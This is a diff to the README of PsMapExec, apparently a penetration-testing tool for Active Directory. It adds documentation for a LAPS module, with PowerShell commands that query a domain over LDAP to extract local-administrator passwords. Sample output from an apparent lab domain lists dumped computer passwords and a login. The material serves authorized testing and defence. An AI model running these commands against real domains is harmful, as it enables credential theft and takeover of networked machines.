@@ -25,6 +25,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#filezilla">Filezilla</a></li>
   <li><a href="#firefox">Firefox</a></li>
   <li><a href="#kerbdump">Kerbdump</a></li>
+  <li><a href="#laps">LAPS</a></li>
   <li><a href="#logonpasswords">LogonPasswords</a></li>
   <li><a href="#lsa">LSA</a></li>
   <li><a href="#mdf">MDF</a></li>
@@ -95,6 +96,7 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   </li>
   <li><a href="#credential-extraction">Credential Extraction</a>
     <ul>
+      <li><a href="#laps">LAPS</a></li>
       <li><a href="#gmsa">GMSA</a></li>
       <li><a href="#timeroast">TimeRoast</a></li>
     </ul>
@@ -2654,6 +2656,41 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 ```
 
 ## Credential Extraction
+
+### LAPS
+
+Authenticate and decrypt Legacy v1 or Modern Windows v2 LAPS credentials.
+
+```powershell
+# Try all
+PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module LAPS
+
+# Target a specific DN
+PsMapExec LDAP -Targets [Target] -Domain [Domain] -Module LAPS  -TargetDN 'CN=CASTELBLACK,CN=Computers,DC=north,DC=sevenkingdoms,DC=local'
+```
+
+&nbsp;
+
+> Example Output
+```
+PS > PsMapExec ldap -t KINGSLANDING -module LAPS -u moe -p Password123 -d sevenkingdoms.local
+
+LDAP   10.4.10.10      KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server 2019 Standard Evaluation   [+] SUCCESS
+
+[*] Legacy LAPS
+
+ComputerName Password
+------------ --------
+THE-EYRIE$   MZ1$1h2#-T7j2x
+WS02$        01;g;6d2LQYyet
+
+[*] Windows LAPS
+
+ComputerName Username   Password       Attribute
+------------ --------   --------       ---------
+CASTELBLACK$ laps_admin }/Jn2}x@-xW$Mg msLAPS-Password
+DREADFORT$   laps_admin qR8$vP2#nT1k4m msLAPS-EncryptedPassword
+```
 
 ### GMSA
 Dumps GMSA credentials
